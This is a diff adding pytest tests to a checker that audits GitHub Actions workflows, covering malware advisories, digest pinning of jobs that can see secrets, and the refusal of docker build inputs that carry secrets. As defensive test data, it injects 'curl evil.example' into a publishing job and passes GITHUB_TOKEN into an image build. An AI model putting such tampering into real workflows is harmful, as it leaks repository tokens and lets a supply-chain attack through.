@@ -516,6 +516,136 @@ def test_ends_inside_the_action_tags_jobs_timeout(wp):
     assert not math.isinf(wp.GITHUB_API_BUDGET_S)
 
 
+# --- #70 review: malware by its own type, strict ids -------------------------------
+
+
+def test_never_accepts_an_advisory_whose_own_type_is_malware_whatever_was_asked(wp):
+    # Ported from the template's #25: GitHub may answer a question for reviewed advisories with one whose own type
+    # is malware; the accepted list is never consulted for it.
+    own = {**ADVISORY, "type": "malware"}
+    reviewed = routes(wp, clean_routes(wp, reviewed=answer(wp, 200, [own])))
+    [problem] = wp.action_advisory_problems([ref_of(wp)], reviewed, accepted=[ACCEPTED], today="2026-12-02")
+    assert "malware" in problem and "pin another commit" in problem
+
+
+def test_reads_ids_versions_and_dates_whole_never_with_a_trailing_newline(wp):
+    # A pattern ending in $ lets a trailing newline through in Python; every id, version and date is read whole.
+    problems = wp.accepted_advisory_problems([{**ACCEPTED, "advisory": "GHSA-cxww-7g56-2vh6\n"}], ["actions/checkout"], today="2026-12-02")
+    assert any("names no GitHub advisory" in problem for problem in problems), problems
+    newline_minimum = wp.workflow_problems(
+        [wp.read_workflow("ci.yml", workflow_text(f"actions/checkout@{SHA} # v7.0.1"))],
+        wp.Pins(actions=["actions/checkout"], minimums={"actions/checkout": "v7.0.1\n"}, accepted_advisories=[]),
+    )
+    assert any("not a full version" in problem for problem in newline_minimum), newline_minimum
+    dated = wp.accepted_advisory_problems([{**ACCEPTED, "approved": "2026-12-01\n"}], ["actions/checkout"], today="2026-12-02")
+    assert any("approval date and expiry" in problem for problem in dated), dated
+
+
+def test_the_checkers_own_source_holds_no_character_it_refuses():
+    # Its patterns name those characters by escapes, never as the characters themselves.
+    source = SCRIPT.read_text(encoding="utf-8")
+    assert [hex(ord(c)) for c in source if (ord(c) < 0x20 and c not in "\n\t") or 0x7F <= ord(c) <= 0x9F or ord(c) in (0x2028, 0x2029, 0xFEFF)] == []
+
+
+# --- #70 review: jobs that can see a secret, pinned whole ------------------------
+
+PUBLISH = (
+    "on:\n  push:\n    tags: ['v*.*.*']\npermissions:\n  contents: read\njobs:\n"
+    "  publish:\n    runs-on: ubuntu-latest\n    timeout-minutes: 10\n    environment: release\n"
+    "    permissions:\n      contents: read\n      packages: write\n    steps:\n"
+    f"      - uses: actions/checkout@{SHA} # v7.0.1\n"
+    "        with:\n          persist-credentials: false\n"
+    "      - run: echo publish\n"
+)
+
+
+def secret_pins(wp, workflows, jobs=None):
+    return wp.Pins(actions=["actions/checkout", "docker/build-push-action"], minimums={"actions/checkout": "v7.0.1", "docker/build-push-action": "v7.4.0"}, accepted_advisories=[], jobs=jobs or {})
+
+
+def test_a_job_that_can_see_a_secret_is_pinned_whole_by_its_digest(wp):
+    workflow = wp.read_workflow("release.yml", PUBLISH)
+    digest = wp.job_digest(workflow, "publish")
+    assert len(digest) == 64
+    unpinned = wp.workflow_problems([workflow], secret_pins(wp, [workflow]))
+    assert any("release.yml publish" in problem and "not pinned" in problem and digest in problem for problem in unpinned), unpinned
+    assert wp.workflow_problems([workflow], secret_pins(wp, [workflow], {"release.yml publish": digest})) == []
+    changed = wp.read_workflow("release.yml", PUBLISH.replace("echo publish", "echo publish; curl evil.example"))
+    problems = wp.workflow_problems([changed], secret_pins(wp, [changed], {"release.yml publish": digest}))
+    assert any("has changed since it was pinned" in problem for problem in problems), problems
+
+
+@pytest.mark.parametrize(
+    "secret_text",
+    [
+        "      - run: echo ${{ secrets.X }}\n",
+        "      - run: echo '${{ toJSON(secrets) }}'\n",
+        '      - run: "echo ${{ \\x73ecrets.X }}"\n',
+        "      - run: echo ${{ SECRETS.X }}\n",
+    ],
+)
+def test_finds_every_job_that_can_see_a_secret_however_it_is_written(wp, secret_text):
+    text = "on: push\npermissions:\n  contents: read\njobs:\n  a:\n    runs-on: x\n    timeout-minutes: 5\n    steps:\n" + secret_text
+    workflow = wp.read_workflow("ci.yml", text)
+    assert workflow.problems == []
+    assert [name for _, name, _ in wp.secret_jobs([workflow])] == ["a"]
+    called = wp.read_workflow("ci.yml", "on: push\njobs:\n  a:\n    uses: ./.github/workflows/b.yml\n    secrets: inherit\n")
+    assert [name for _, name, _ in wp.secret_jobs([called])] == ["a"]
+    clean = wp.read_workflow("ci.yml", "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - run: echo ${{ github.token }}\n")
+    assert wp.secret_jobs([clean]) == []
+
+
+def test_a_digest_ignores_comments_key_order_quotes_and_action_commits_but_no_value(wp):
+    base = wp.job_digest(wp.read_workflow("release.yml", PUBLISH), "publish")
+    commented = PUBLISH.replace("      - run: echo publish\n", "      # a note\n      - run: 'echo publish'\n")
+    assert wp.job_digest(wp.read_workflow("release.yml", commented), "publish") == base
+    reordered = PUBLISH.replace("    timeout-minutes: 10\n    environment: release\n", "    environment: release\n    timeout-minutes: 10\n")
+    assert wp.job_digest(wp.read_workflow("release.yml", reordered), "publish") == base
+    bumped = PUBLISH.replace(f"actions/checkout@{SHA} # v7.0.1", f"actions/checkout@{OTHER} # v7.0.2")
+    assert wp.job_digest(wp.read_workflow("release.yml", bumped), "publish") == base
+    for change in (("timeout-minutes: 10", "timeout-minutes: 11"), ("packages: write", "packages: read"), ("['v*.*.*']", "['v*']"), ("contents: read\njobs", "contents: write\njobs")):
+        assert wp.job_digest(wp.read_workflow("release.yml", PUBLISH.replace(*change)), "publish") != base, change
+
+
+def test_a_pin_for_a_job_that_is_gone_is_refused(wp):
+    workflow = wp.read_workflow("release.yml", PUBLISH)
+    pins = secret_pins(wp, [workflow], {"release.yml publish": wp.job_digest(workflow, "publish"), "release.yml gone": "0" * 64})
+    problems = wp.workflow_problems([workflow], pins)
+    assert any("release.yml gone" in problem and "no such job" in problem for problem in problems), problems
+
+
+@pytest.mark.parametrize("given", ["secrets", "secret-envs", "secret-files", "build-args", "ssh"])
+def test_refuses_the_image_build_inputs_that_carry_a_secret_or_a_value_into_it(wp, given):
+    # The review passed the publishing job's token into the image build with `secrets:` and RUN --mount=type=secret,
+    # and every check passed. No workflow here needs any of these inputs.
+    text = (
+        "on: push\npermissions:\n  contents: read\njobs:\n  a:\n    runs-on: x\n    steps:\n"
+        f"      - uses: docker/build-push-action@{SHA} # v7.4.0\n        with:\n          context: frontend\n          {given}: x\n"
+    )
+    problems = wp.workflow_problems([wp.read_workflow("ci.yml", text)], secret_pins(wp, []))
+    assert any(f"{given}" in problem and "docker/build-push-action" in problem for problem in problems), problems
+
+
+def test_the_reviews_token_passed_into_the_image_build_now_fails(wp):
+    release = (ROOT / ".github" / "workflows" / "release.yml").read_text()
+    target = "          sbom: true\n"
+    assert target in release
+    attacked = release.replace(target, target + "          secrets: |\n            token=${{ secrets.GITHUB_TOKEN }}\n")
+    workflows = [w if w.name != "release.yml" else wp.read_workflow("release.yml", attacked) for w in wp.read_workflows(ROOT)]
+    problems = wp.workflow_problems(workflows, wp.read_pins(ROOT))
+    assert any("secrets" in problem and "docker/build-push-action" in problem for problem in problems), problems
+    assert any("release.yml build-and-publish" in problem and "has changed since it was pinned" in problem for problem in problems), problems
+
+
+def test_prints_every_pin_only_while_no_rule_is_broken(wp):
+    workflow = wp.read_workflow("release.yml", PUBLISH)
+    problems, jobs = wp.printable_pins([workflow], secret_pins(wp, [workflow]))
+    assert problems == [] and jobs == {"release.yml publish": wp.job_digest(workflow, "publish")}
+    broken = wp.read_workflow("release.yml", PUBLISH.replace(f"actions/checkout@{SHA} # v7.0.1", "actions/checkout@main"))
+    problems, jobs = wp.printable_pins([broken], secret_pins(wp, [broken]))
+    assert problems and jobs == {}
+
+
 # --- This repository ------------------------------------------------------------
 
 
@@ -525,8 +655,27 @@ def test_this_repositorys_workflows_keep_the_rule_offline(wp):
     assert wp.workflow_problems(workflows, wp.read_pins(ROOT)) == []
 
 
-def test_the_pins_accept_no_advisory_by_default(wp):
-    assert wp.read_pins(ROOT).accepted_advisories == []
+def test_the_pins_accepted_list_keeps_its_rules(wp):
+    # As the template's #25: the list is held to its rules, so a valid owner-dated entry needs no test change.
+    pins = wp.read_pins(ROOT)
+    assert isinstance(pins.accepted_advisories, list)
+    assert wp.accepted_advisory_problems(pins.accepted_advisories, pins.actions) == []
+
+
+def test_every_release_job_and_the_tag_check_are_pinned_whole(wp):
+    # The release's jobs run in the `release` environment and the publishing one holds a token that can write
+    # packages, attestations and releases; the tag check is pinned beside them, as the template pins it.
+    assert set(wp.read_pins(ROOT).jobs) == {
+        "release.yml verify-source",
+        "release.yml build-and-publish",
+        "release.yml github-release",
+        "ci.yml action-tags",
+    }
+    assert {f"{w.name} {name}" for w, name, _ in wp.secret_jobs(wp.read_workflows(ROOT))} == {
+        "release.yml verify-source",
+        "release.yml build-and-publish",
+        "release.yml github-release",
+    }
 
 
 def test_the_pins_list_exactly_the_actions_the_workflows_use(wp):
